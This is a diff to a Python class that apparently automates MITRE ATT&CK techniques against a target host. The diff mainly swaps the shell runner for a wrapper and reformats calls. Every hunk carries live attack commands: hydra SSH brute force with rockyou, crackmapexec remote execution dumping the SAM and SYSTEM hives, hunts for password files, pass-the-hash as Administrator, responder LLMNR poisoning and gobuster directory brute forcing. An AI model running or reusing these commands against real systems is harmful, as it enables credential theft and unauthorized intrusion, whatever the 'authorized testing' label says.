@@ -9,9 +9,7 @@ All 15 tactics with mapped techniques.
 For authorized security testing only.
 """
 import subprocess
-import json
-import os
-from datetime import datetime
+from modules import safe_exec
 
 
 class MITREAttack:
@@ -22,7 +20,7 @@ class MITREAttack:
     def run_command(self, cmd, timeout=30):
         """Execute command and return output"""
         try:
-            result = subprocess.run(cmd, shell=True, capture_output=True, text=True, timeout=timeout)
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             return result.stdout + result.stderr
         except subprocess.TimeoutExpired:
             return f"[!] Command timed out after {timeout}s"
@@ -51,7 +49,9 @@ class MITREAttack:
 
     def T1595_003_active_scanning_wordlist(self, target):
         self.log(f"[*] T1595.003: Directory brute force on {target}")
-        output = self.run_command(f"gobuster dir -u http://{target} -w /usr/share/wordlists/dirb/common.txt -t 20 -q --no-error", timeout=60)
+        output = self.run_command(
+            f"gobuster dir -u http://{target} -w /usr/share/wordlists/dirb/common.txt -t 20 -q --no-error",
+            timeout=60)
         self.results['T1595_003'] = output
         return output
 
@@ -93,7 +93,8 @@ class MITREAttack:
 
     def T1591_001_gather_org(self, target):
         self.log(f"[*] T1591.001: Physical location gathering for {target}")
-        output = self.run_command(f"curl -s 'https://ipinfo.io/{target}/json' 2>/dev/null || echo 'Could not resolve IP info'")
+        output = self.run_command(
+            f"curl -s 'https://ipinfo.io/{target}/json' 2>/dev/null || echo 'Could not resolve IP info'")
         self.results['T1591_001'] = output
         return output
 
@@ -357,8 +358,7 @@ class MITREAttack:
         self.log(f"[*] T1053.003: Checking for cron-based persistence on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'cat /etc/crontab 2>/dev/null || schtasks /query' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1053_003'] = output
         return output
 
@@ -415,8 +415,7 @@ class MITREAttack:
         self.log(f"[*] T1543.001: Systemd service persistence check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'systemctl list-unit-files --type=service' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1543_001'] = output
         return output
 
@@ -424,8 +423,7 @@ class MITREAttack:
         self.log(f"[*] T1543.003: Windows service persistence check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'sc query type= service state= all | findstr SERVICE_NAME' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1543_003'] = output
         return output
 
@@ -441,8 +439,7 @@ class MITREAttack:
         self.log(f"[*] T1547.001: Registry run key persistence check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'reg query HKLM\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1547_001'] = output
         return output
 
@@ -558,8 +555,7 @@ class MITREAttack:
         self.log(f"[*] T1112: Registry modification check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'reg query HKLM\\\\SYSTEM\\\\CurrentControlSet\\\\Control' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1112'] = output
         return output
 
@@ -575,8 +571,7 @@ class MITREAttack:
         self.log(f"[*] T1202: Indirect command execution check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'where certutil 2>nul && where mshta 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1202'] = output
         return output
 
@@ -622,8 +617,7 @@ class MITREAttack:
         self.log(f"[*] T1003.001: LSASS memory dump attempt on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'reg save HKLM\\\\SYSTEM C:\\\\temp\\\\system.hiv 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1003_001'] = output
         return output
 
@@ -631,8 +625,7 @@ class MITREAttack:
         self.log(f"[*] T1003.002: SAM database dump attempt on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'reg save HKLM\\\\SAM C:\\\\temp\\\\sam.hiv 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1003_002'] = output
         return output
 
@@ -649,8 +642,7 @@ class MITREAttack:
         self.log(f"[*] T1110: Brute force attack on {target}")
         output = self.run_command(
             f"hydra -L /usr/share/wordlists/metasploit/unix_users.txt -P /usr/share/wordlists/rockyou.txt {target} ssh -t 4 -f 2>/dev/null | tail -10",
-            timeout=120
-        )
+            timeout=120)
         self.results['T1110'] = output
         return output
 
@@ -665,9 +657,8 @@ class MITREAttack:
     def T1557_001_llmnr_nbt_ns(self, target):
         self.log(f"[*] T1557.001: LLMNR/NBT-NS poisoning check on {target}")
         output = self.run_command(
-            f"responder -I eth0 -wrf 2>/dev/null & echo 'Responder started - check for captured hashes' || echo 'Responder not available'",
-            timeout=10
-        )
+            "responder -I eth0 -wrf 2>/dev/null & echo 'Responder started - check for captured hashes' || echo 'Responder not available'",
+            timeout=10)
         self.results['T1557_001'] = output
         return output
 
@@ -675,8 +666,7 @@ class MITREAttack:
         self.log(f"[*] T1555: Password store extraction on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'dir /s C:\\\\Users\\\\*\\\\*password* 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1555'] = output
         return output
 
@@ -684,8 +674,7 @@ class MITREAttack:
         self.log(f"[*] T1552.001: Credentials in files check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'findstr /si password *.txt *.ini *.config 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1552_001'] = output
         return output
 
@@ -854,8 +843,7 @@ class MITREAttack:
         self.log(f"[*] T1550.002: Pass the Hash on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} --pass-the-hash -u Administrator -H '' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1550_002'] = output
         return output
 
@@ -917,8 +905,7 @@ class MITREAttack:
         self.log(f"[*] T1119: Automatic collection check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'dir /s /b C:\\\\Users\\\\*\\\\Documents\\\\* 2>nul | head -20' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1119'] = output
         return output
 
@@ -943,8 +930,7 @@ class MITREAttack:
         self.log(f"[*] T1056.002: Input capture (GUI input) check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'tasklist /m 2>nul | findstr /i mouse' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1056_002'] = output
         return output
 
@@ -952,8 +938,7 @@ class MITREAttack:
         self.log(f"[*] T1125: Video capture capability check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'where ffmpeg 2>nul || where powershell 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1125'] = output
         return output
 
@@ -970,8 +955,7 @@ class MITREAttack:
         self.log(f"[*] T1560.001: Archive collected data check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'where rar 2>nul || where 7z 2>nul || where zip 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1560_001'] = output
         return output
 
@@ -1177,8 +1161,7 @@ class MITREAttack:
         self.log(f"[*] T1029: Scheduled data transfer check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'schtasks /query /fo LIST 2>nul | findstr /i transfer' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1029'] = output
         return output
 
@@ -1224,8 +1207,7 @@ class MITREAttack:
         self.log(f"[*] T1491.001: Internal defacement check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'dir C:\\\\inetpub\\\\wwwroot 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1491_001'] = output
         return output
 
@@ -1263,8 +1245,7 @@ class MITREAttack:
         self.log(f"[*] T1561: Disk wipe capability check on {target}")
         output = self.run_command(
             f"crackmapexec smb {target} -x 'wmic diskdrive get model,size 2>nul' 2>/dev/null || echo 'SMB not accessible'",
-            timeout=30
-        )
+            timeout=30)
         self.results['T1561'] = output
         return output
 
